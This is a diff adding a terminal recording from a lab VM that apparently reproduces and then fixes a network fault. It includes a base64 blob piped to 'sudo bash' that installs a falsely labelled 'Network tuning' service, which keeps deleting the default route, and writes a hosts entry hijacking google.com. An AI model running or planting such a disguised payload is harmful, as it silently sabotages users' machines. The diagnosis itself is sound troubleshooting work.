@@ -1,0 +1,101 @@
+Script started on 2027-01-02 11:18:35+00:00 [TERM="xterm-256color" TTY="/dev/pts/0" COLUMNS="104" LINES="41"]
+[?2004h]0;ayaulym@lab01: ~[01;32mayaulym@lab01[00m:[01;34m~[00m$ [7mPS1='[\t] \u@\h:\w\$ '[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[CPS1='[\t] \u@\h:\w\$ '
+[?2004l[?2004h[11:18:42] ayaulym@lab01:~$ [7mcat > /tmp/f.b64[27mcat > /tmp/f.b64
+[?2004l
+c2V0IC1lCmNhdCA+IC91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaCA8PCdYJwojIS9iaW4vYmFzaAp3aGlsZSB0cnVlOyBkbwogIGlwIHJvdXRlIGRlbCBkZWZhdWx0IDI+L2Rldi9udWxsCiAgc2xlZXAgMjAKZG9uZQpYCmNobW9kIDc1NSAvdXNyL2xvY2FsL3NiaW4vbmV0LXR1bmUuc2gKY2F0ID4gL2V0Yy9zeXN0ZW1kL3N5c3RlbS9uZXQtdHVuZS5zZXJ2aWNlIDw8J1gnCltVbml0XQpEZXNjcmlwdGlvbj1OZXR3b3JrIHR1bmluZwpBZnRlcj1uZXR3b3JrLW9ubGluZS50YXJnZXQKV2FudHM9bmV0d29yay1vbmxpbmUudGFyZ2V0CgpbU2VydmljZV0KRXhlY1N0YXJ0PS91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaApSZXN0YXJ0PWFsd2F5cwoKW0luc3RhbGxdCldhbnRlZEJ5PW11bHRpLXVzZXIudGFyZ2V0ClgKc3lzdGVtY3RsIGRhZW1vbi1yZWxvYWQKc3lzdGVtY3RsIGVuYWJsZSAtLW5vdyBuZXQtdHVuZS5zZXJ2aWNlID4vZGV2L251bGwgMj4mMQpwcmludGYgJ1xuMTAuMTMuMzcuNSAgIGdvb2dsZS5jb20gd3d3Lmdvb2dsZS5jb21cbicgPj4gL2V0Yy9ob3N0cwplY2hvICJkb25lIgo=
+base64 -d /tmp/f.b64 | sudo bash
+^C
+[?2004h[11:22:44] ayaulym@lab01:~$ [7mrm -f /tmp/f.b64[27mrm -f /tmp/f.b64
+[?2004l[?2004h[11:22:50] ayaulym@lab01:~$ [7mecho 'c2V0IC1lCmNhdCA+IC91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaCA8PCdYJwojIS9iaW[27m[7m4[27m[7mvYmFzaAp3aGlsZSB0cnVlOyBkbwogIGlwIHJvdXRlIGRlbCBkZWZhdWx0IDI+L2Rldi9udWxsCiAgc2xlZXAgMjAKZG9uZQpYCmNobW[27m[7m9[27m[7mkIDc1NSAvdXNyL2xvY2FsL3NiaW4vbmV0LXR1bmUuc2gKY2F0ID4gL2V0Yy9zeXN0ZW1kL3N5c3RlbS9uZXQtdHVuZS5zZXJ2aWNlID[27m[7mw[27m[7m8J1gnCltVbml0XQpEZXNjcmlwdGlvbj1OZXR3b3JrIHR1bmluZwpBZnRlcj1uZXR3b3JrLW9ubGluZS50YXJnZXQKV2FudHM9bmV0d2[27m[7m9[27m[7myay1vbmxpbmUudGFyZ2V0CgpbU2VydmljZV0KRXhlY1N0YXJ0PS91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaApSZXN0YXJ0PWFsd2[27m[7mF[27m[7m5cwoKW0luc3RhbGxdCldhbnRlZEJ5PW11bHRpLXVzZXIudGFyZ2V0ClgKc3lzdGVtY3RsIGRhZW1vbi1yZWxvYWQKc3lzdGVtY3RsIG[27m[7mV[27m[7muYWJsZSAtLW5vdyBuZXQtdHVuZS5zZXJ2aWNlID4vZGV2L251bGwgMj4mMQpwcmludGYgJ1xuMTAuMTMuMzcuNSAgIGdvb2dsZS5jb2[27m[7m0[27m[7mgd3d3Lmdvb2dsZS5jb21cbicgPj4gL2V0Yy9ob3N0cwplY2hvICJkb25lIgo=' | base64 -d | sudo bash[27m[A[A[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cecho 'c2V0IC1lCmNhdCA+IC91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaCA8PCdYJwojIS9iaW4vYmFzaAp3aGlsZSB0cnVlOyBkbwogIGlwIHJvdXRlIGRlbCBkZWZhdWx0IDI+L2Rldi9udWxsCiAgc2xlZXAgMjAKZG9uZQpYCmNobW9kIDc1NSAvdXNyL2xvY2FsL3NiaW4vbmV0LXR1bmUuc2gKY2F0ID4gL2V0Yy9zeXN0ZW1kL3N5c3RlbS9uZXQtdHVuZS5zZXJ2aWNlIDw8J1gnCltVbml0XQpEZXNjcmlwdGlvbj1OZXR3b3JrIHR1bmluZwpBZnRlcj1uZXR3b3JrLW9ubGluZS50YXJnZXQKV2FudHM9bmV0d29yay1vbmxpbmUudGFyZ2V0CgpbU2VydmljZV0KRXhlY1N0YXJ0PS91c3IvbG9jYWwvc2Jpbi9uZXQtdHVuZS5zaApSZXN0YXJ0PWFsd2F5cwoKW0luc3RhbGxdCldhbnRlZEJ5PW11bHRpLXVzZXIudGFyZ2V0ClgKc3lzdGVtY3RsIGRhZW1vbi1yZWxvYWQKc3lzdGVtY3RsIGVuYWJsZSAtLW5vdyBuZXQtdHVuZS5zZXJ2aWNlID4vZGV2L251bGwgMj4mMQpwcmludGYgJ1xuMTAuMTMuMzcuNSAgIGdvb2dsZS5jb20gd3d3Lmdvb2dsZS5jb21cbicgPj4gL2V0Yy9ob3N0cwplY2hvICJkb25lIgo=' | base64 -d | sudo bash
+[?2004l[sudo: authenticate] Password: *********         
+done
+[?2004h[11:23:11] ayaulym@lab01:~$ [7mip route | tee ~/ilyas-repro/ilyas-01-route.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cip route | tee ~/ilyas-repro/ilyas-01-route.txt
+[?2004l192.168.245.0/24 dev ens33 proto kernel scope link src 192.168.245.129 metric 100 
+192.168.245.2 dev ens33 proto dhcp scope link src 192.168.245.129 metric 100 
+[?2004h[11:23:39] ayaulym@lab01:~$ [7mping -c 3 8.8.8.8 2>&1 | tee ~/ilyas-repro/ilyas-02-ping-ip.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cping -c 3 8.8.8.8 2>&1 | tee ~/ilyas-repro/ilyas-02-ping-ip.txt
+[?2004lping: connect: Network is unreachable
+[?2004h[11:24:35] ayaulym@lab01:~$ [7mping -c 3 google.com 2>&1 | tee ~/ilyas-repro/ilyas-03-ping-name.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cping -c 3 google.com 2>&1 | tee ~/ilyas-repro/ilyas-03-ping-name.txt
+[?2004lping: connect: Network is unreachable
+[?2004h[11:24:41] ayaulym@lab01:~$ [7msystemctl list-units --type=service --state=running | grep -i tune[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csystemctl list-units --type=service --state=running | grep -i tune
+[?2004l  net-[01;31m[Ktune[m[K.service            loaded active running Network tuning
+[?2004h[11:25:10] ayaulym@lab01:~$ [7msystemctl cat net-tune.service[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csystemctl cat net-tune.service
+[?2004l[?1h=[0;1;34m# ]8;;file://lab01/etc/systemd/system/net-tune.service\/etc/systemd/system/net-tune.service]8;;\[0m[m]8;;\
+[0;1;36m[Unit][0m[m
+[0;1;32mDescription=[0mNetwork tuning[m
+[0;1;32mAfter=[0mnetwork-online.target[m
+[0;1;32mWants=[0mnetwork-online.target[m
+[m
+[0;1;36m[Service][0m[m
+[0;1;32mExecStart=[0m/usr/local/sbin/net-tune.sh[m
+[0;1;32mRestart=[0malways[m
+[m
+[0;1;36m[Install][0m[m
+[0;1;32mWantedBy=[0mmulti-user.target[m
+[K[?1l>[?2004h[11:25:18] ayaulym@lab01:~$ [7mcat /usr/local/sbin/net-tune.sh | tee ~/ilyas-repro/ilyas-04-service.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Ccat /usr/local/sbin/net-tune.sh | tee ~/ilyas-repro/ilyas-04-service.txt
+[?2004l#!/bin/bash
+while true; do
+  ip route del default 2>/dev/null
+  sleep 20
+done
+[?2004h[11:25:46] ayaulym@lab01:~$ [7msystemctl cat net-tune.service >> ~/ilyas-repro/ilyas-04-service.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csystemctl cat net-tune.service >> ~/ilyas-repro/ilyas-04-service.txt
+[?2004l[?2004h[11:25:51] ayaulym@lab01:~$ [7mgetent hosts google.com | tee ~/ilyas-repro/ilyas-05-hosts.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgetent hosts google.com | tee ~/ilyas-repro/ilyas-05-hosts.txt
+[?2004l10.13.37.5      google.com www.google.com
+[?2004h[11:26:00] ayaulym@lab01:~$ [7mgrep 10.13.37 /etc/hosts | tee -a ~/ilyas-repro/ilyas-05-hosts.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgrep 10.13.37 /etc/hosts | tee -a ~/ilyas-repro/ilyas-05-hosts.txt
+[?2004l10.13.37.5   google.com www.google.com
+[?2004h[11:26:06] ayaulym@lab01:~$ [7msudo systemctl disable --now net-tune.service[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo systemctl disable --now net-tune.service
+[?2004lRemoved '/etc/systemd/system/multi-user.target.wants/net-tune.service'.
+[?2004h[11:26:49] ayaulym@lab01:~$ [7msudo ip route add default via 192.168.245.2[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo ip route add default via 192.168.245.2
+[?2004l[?2004h[11:26:59] ayaulym@lab01:~$ [7msudo sed -i '/10.13.37.5/d' /etc/hosts[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo sed -i '/10.13.37.5/d' /etc/hosts
+[?2004l[?2004h[11:27:06] ayaulym@lab01:~$ [7mip route | tee ~/ilyas-repro/ilyas-06-fixed-route.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cip route | tee ~/ilyas-repro/ilyas-06-fixed-route.txt
+[?2004ldefault via 192.168.245.2 dev ens33 
+192.168.245.0/24 dev ens33 proto kernel scope link src 192.168.245.129 metric 100 
+192.168.245.2 dev ens33 proto dhcp scope link src 192.168.245.129 metric 100 
+[?2004h[11:27:32] ayaulym@lab01:~$ [7mping -c 3 8.8.8.8 2>&1 | tee ~/ilyas-repro/ilyas-07-fixed-ip.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cping -c 3 8.8.8.8 2>&1 | tee ~/ilyas-repro/ilyas-07-fixed-ip.txt
+[?2004lPING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
+64 bytes from 8.8.8.8: icmp_seq=1 ttl=128 time=85.3 ms
+64 bytes from 8.8.8.8: icmp_seq=2 ttl=128 time=71.2 ms
+64 bytes from 8.8.8.8: icmp_seq=3 ttl=128 time=71.4 ms
+
+--- 8.8.8.8 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2003ms
+rtt min/avg/max/mdev = 71.169/75.943/85.271/6.596 ms
+[?2004h[11:27:51] ayaulym@lab01:~$ [7m69/75.943/85.271/6.596 ms[27m
+[7m[11:27:51] ayaulym@lab01:~$[27m[A[C69/75.943/85.271/6.596 ms
+[11:27:51] ayaulym@lab01:~$ [7m$[27m[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[K[7mgetent hosts google.com | tee ~/ilyas-repro/ilyas-08-fixed-name.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgetent hosts google.com | tee ~/ilyas-repro/ilyas-08-fixed-name.txt
+[?2004l2a00:1450:4001:c25::8b google.com
+2a00:1450:4001:c25::64 google.com
+2a00:1450:4001:c25::71 google.com
+2a00:1450:4001:c25::66 google.com
+[?2004h[11:28:34] ayaulym@lab01:~$ [7mping -c 3 google.com 2>&1 | tee -a ~/ilyas-repro/ilyas-08-fixed-name.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cping -c 3 google.com 2>&1 | tee -a ~/ilyas-repro/ilyas-08-fixed-name.txt
+[?2004lPING google.com (142.251.20.139) 56(84) bytes of data.
+64 bytes from bx-in-f139.1e100.net (142.251.20.139): icmp_seq=1 ttl=128 time=69.6 ms
+64 bytes from bx-in-f139.1e100.net (142.251.20.139): icmp_seq=2 ttl=128 time=69.0 ms
+64 bytes from bx-in-f139.1e100.net (142.251.20.139): icmp_seq=3 ttl=128 time=69.3 ms
+
+--- google.com ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2003ms
+rtt min/avg/max/mdev = 68.968/69.273/69.583/0.251 ms
+[?2004h[11:28:42] ayaulym@lab01:~$ [7mexit[27mexit
+[?2004lexit
+
+Script done on 2027-01-02 11:29:21+00:00 [COMMAND_EXIT_CODE="0"]
+Script started on 2027-01-02 11:31:44+00:00 [TERM="xterm-256color" TTY="/dev/pts/0" COLUMNS="104" LINES="41"]
+[?2004h]0;ayaulym@lab01: ~[01;32mayaulym@lab01[00m:[01;34m~[00m$ [7msystemctl is-enabled net-tune.service[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csystemctl is-enabled net-tune.service
+[?2004ldisabled
+[?2004h]0;ayaulym@lab01: ~[01;32mayaulym@lab01[00m:[01;34m~[00m$ [7mip route | tee ~/ilyas-repro/ilyas-09-after-reboot.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cip route | tee ~/ilyas-repro/ilyas-09-after-reboot.txt
+[?2004ldefault via 192.168.245.2 dev ens33 proto dhcp src 192.168.245.129 metric 100 
+192.168.245.0/24 dev ens33 proto kernel scope link src 192.168.245.129 metric 100 
+192.168.245.2 dev ens33 proto dhcp scope link src 192.168.245.129 metric 100 
+[?2004h]0;ayaulym@lab01: ~[01;32mayaulym@lab01[00m:[01;34m~[00m$ [7mping -c 3 google.com 2>&1 | tee -a ~/ilyas-repro/ilyas-09-after-reboot.txt[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cping -c 3 google.com 2>&1 | tee -a ~/ilyas-repro/ilyas-09-after-reboot.txt
+[?2004lPING google.com (192.178.183.139) 56(84) bytes of data.
+64 bytes from lcfraw-in-f139.1e100.net (192.178.183.139): icmp_seq=1 ttl=128 time=85.0 ms
+64 bytes from lcfraw-in-f139.1e100.net (192.178.183.139): icmp_seq=2 ttl=128 time=83.0 ms
+64 bytes from lcfraw-in-f139.1e100.net (192.178.183.139): icmp_seq=3 ttl=128 time=84.0 ms
+
+--- google.com ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2002ms
+rtt min/avg/max/mdev = 83.000/83.991/84.950/0.796 ms
+[?2004h]0;ayaulym@lab01: ~[01;32mayaulym@lab01[00m:[01;34m~[00m$ [7mexit[27mexit
+[?2004lexit
+
+Script done on 2027-01-02 11:32:30+00:00 [COMMAND_EXIT_CODE="0"]
